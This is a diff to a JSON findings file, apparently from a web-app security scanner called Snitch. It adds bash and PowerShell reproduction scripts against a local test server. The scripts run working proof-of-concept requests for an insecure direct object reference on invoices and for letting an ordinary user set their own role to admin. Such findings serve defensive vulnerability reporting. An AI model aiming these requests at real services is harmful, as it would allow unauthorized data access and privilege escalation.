@@ -30,7 +30,11 @@
     "poc": {
       "curl": "curl -X GET http://localhost:8000/invoices/1 -H 'Authorization: Bearer <other_token>'",
       "response": "{\"id\":1,\"owner_id\":2,\"amount\":100.0,\"note\":\"MARKER-d07cd3\"}",
-      "fix": "Check invoice.owner_id == current user before returning it."
+      "fix": "Check invoice.owner_id == current user before returning it.",
+      "repro": {
+        "bash": "BASE=http://127.0.0.1:8000\nEMAIL=\"judge-$(date +%s)-$RANDOM@snitch.test\"  # new every time, so you can run it again\nLOGIN=\"{\\\"email\\\":\\\"$EMAIL\\\",\\\"password\\\":\\\"judge-demo-pass\\\"}\"\n\n# 1. Sign up a brand-new user\nUSER_ID=$(curl -s -X POST \"$BASE/signup\" -H 'Content-Type: application/json' -d \"$LOGIN\" | python3 -c 'import json,sys; print(json.load(sys.stdin).get(\"id\", \"\"))')\n\n# 2. Log in as that user and keep the token\nTOKEN=$(curl -s -X POST \"$BASE/login\" -H 'Content-Type: application/json' -d \"$LOGIN\" | python3 -c 'import json,sys; d=json.load(sys.stdin); print(d.get(\"token\") or d.get(\"access_token\"))')\n\n# 3. Send the request Snitch flagged\ncurl -s -X GET \"$BASE/invoices/1\" -H \"Authorization: Bearer $TOKEN\"\necho\n\n# Expected: the answer contains MARKER-d07cd3, the secret Snitch planted in another user's data.\n",
+        "powershell": "$Base = 'http://127.0.0.1:8000'\n$Login = @{ email = \"judge-$(Get-Random)@snitch.test\"; password = 'judge-demo-pass' } | ConvertTo-Json\n\n# 1. Sign up a brand-new user\n$User = Invoke-RestMethod -Method Post -Uri \"$Base/signup\" -ContentType \"application/json\" -Body $Login\n\n# 2. Log in as that user and keep the token\n$Reply = Invoke-RestMethod -Method Post -Uri \"$Base/login\" -ContentType \"application/json\" -Body $Login\n$Token = if ($Reply.token) { $Reply.token } elseif ($Reply.access_token) { $Reply.access_token } else { '' }\n\n# 3. Send the request Snitch flagged\nInvoke-RestMethod -Method Get -Uri \"$Base/invoices/1\" -Headers @{ Authorization = \"Bearer $Token\" } | ConvertTo-Json -Depth 5\n\n# Expected: the answer contains MARKER-d07cd3, the secret Snitch planted in another user's data.\n"
+      }
     }
   },
   {
@@ -218,7 +222,11 @@
     "poc": {
       "curl": "curl -X PUT http://localhost:8000/users/2/role -H 'Authorization: Bearer <owner_token>' -H 'Content-Type: application/json' -d '{\"role\":\"admin\"}'",
       "response": "{\"id\":2,\"email\":\"snitch-b5c6-userA@snitch.test\",\"role\":\"admin\"}",
-      "fix": "Require the admin role before changing roles."
+      "fix": "Require the admin role before changing roles.",
+      "repro": {
+        "bash": "BASE=http://127.0.0.1:8000\nEMAIL=\"judge-$(date +%s)-$RANDOM@snitch.test\"  # new every time, so you can run it again\nLOGIN=\"{\\\"email\\\":\\\"$EMAIL\\\",\\\"password\\\":\\\"judge-demo-pass\\\"}\"\n\n# 1. Sign up a brand-new user\nUSER_ID=$(curl -s -X POST \"$BASE/signup\" -H 'Content-Type: application/json' -d \"$LOGIN\" | python3 -c 'import json,sys; print(json.load(sys.stdin).get(\"id\", \"\"))')\n\n# 2. Log in as that user and keep the token\nTOKEN=$(curl -s -X POST \"$BASE/login\" -H 'Content-Type: application/json' -d \"$LOGIN\" | python3 -c 'import json,sys; d=json.load(sys.stdin); print(d.get(\"token\") or d.get(\"access_token\"))')\n\n# 3. Send the request Snitch flagged\ncurl -s -X PUT \"$BASE/users/$USER_ID/role\" -H \"Authorization: Bearer $TOKEN\" -H 'Content-Type: application/json' -d '{\"role\":\"admin\"}'\necho\n\n# Expected: the answer shows \"role\": \"admin\", so a normal user just changed their own role.\n",
+        "powershell": "$Base = 'http://127.0.0.1:8000'\n$Login = @{ email = \"judge-$(Get-Random)@snitch.test\"; password = 'judge-demo-pass' } | ConvertTo-Json\n\n# 1. Sign up a brand-new user\n$User = Invoke-RestMethod -Method Post -Uri \"$Base/signup\" -ContentType \"application/json\" -Body $Login\n\n# 2. Log in as that user and keep the token\n$Reply = Invoke-RestMethod -Method Post -Uri \"$Base/login\" -ContentType \"application/json\" -Body $Login\n$Token = if ($Reply.token) { $Reply.token } elseif ($Reply.access_token) { $Reply.access_token } else { '' }\n\n# 3. Send the request Snitch flagged\nInvoke-RestMethod -Method Put -Uri \"$Base/users/$($User.id)/role\" -Headers @{ Authorization = \"Bearer $Token\" } -ContentType \"application/json\" -Body '{\"role\": \"admin\"}' | ConvertTo-Json -Depth 5\n\n# Expected: the answer shows \"role\": \"admin\", so a normal user just changed their own role.\n"
+      }
     }
   },
   {
@@ -235,7 +243,11 @@
     "poc": {
       "curl": "curl -X PUT http://localhost:8000/users/3/role -H 'Authorization: Bearer <other_token>' -H 'Content-Type: application/json' -d '{\"role\":\"admin\"}'",
       "response": "{\"id\":3,\"email\":\"snitch-b5c6-userB@snitch.test\",\"role\":\"admin\"}",
-      "fix": "Require the admin role before changing roles."
+      "fix": "Require the admin role before changing roles.",
+      "repro": {
+        "bash": "BASE=http://127.0.0.1:8000\nEMAIL=\"judge-$(date +%s)-$RANDOM@snitch.test\"  # new every time, so you can run it again\nLOGIN=\"{\\\"email\\\":\\\"$EMAIL\\\",\\\"password\\\":\\\"judge-demo-pass\\\"}\"\n\n# 1. Sign up a brand-new user\nUSER_ID=$(curl -s -X POST \"$BASE/signup\" -H 'Content-Type: application/json' -d \"$LOGIN\" | python3 -c 'import json,sys; print(json.load(sys.stdin).get(\"id\", \"\"))')\n\n# 2. Log in as that user and keep the token\nTOKEN=$(curl -s -X POST \"$BASE/login\" -H 'Content-Type: application/json' -d \"$LOGIN\" | python3 -c 'import json,sys; d=json.load(sys.stdin); print(d.get(\"token\") or d.get(\"access_token\"))')\n\n# 3. Send the request Snitch flagged\ncurl -s -X PUT \"$BASE/users/$USER_ID/role\" -H \"Authorization: Bearer $TOKEN\" -H 'Content-Type: application/json' -d '{\"role\":\"admin\"}'\necho\n\n# Expected: the answer shows \"role\": \"admin\", so a normal user just changed their own role.\n",
+        "powershell": "$Base = 'http://127.0.0.1:8000'\n$Login = @{ email = \"judge-$(Get-Random)@snitch.test\"; password = 'judge-demo-pass' } | ConvertTo-Json\n\n# 1. Sign up a brand-new user\n$User = Invoke-RestMethod -Method Post -Uri \"$Base/signup\" -ContentType \"application/json\" -Body $Login\n\n# 2. Log in as that user and keep the token\n$Reply = Invoke-RestMethod -Method Post -Uri \"$Base/login\" -ContentType \"application/json\" -Body $Login\n$Token = if ($Reply.token) { $Reply.token } elseif ($Reply.access_token) { $Reply.access_token } else { '' }\n\n# 3. Send the request Snitch flagged\nInvoke-RestMethod -Method Put -Uri \"$Base/users/$($User.id)/role\" -Headers @{ Authorization = \"Bearer $Token\" } -ContentType \"application/json\" -Body '{\"role\": \"admin\"}' | ConvertTo-Json -Depth 5\n\n# Expected: the answer shows \"role\": \"admin\", so a normal user just changed their own role.\n"
+      }
     }
   },
   {
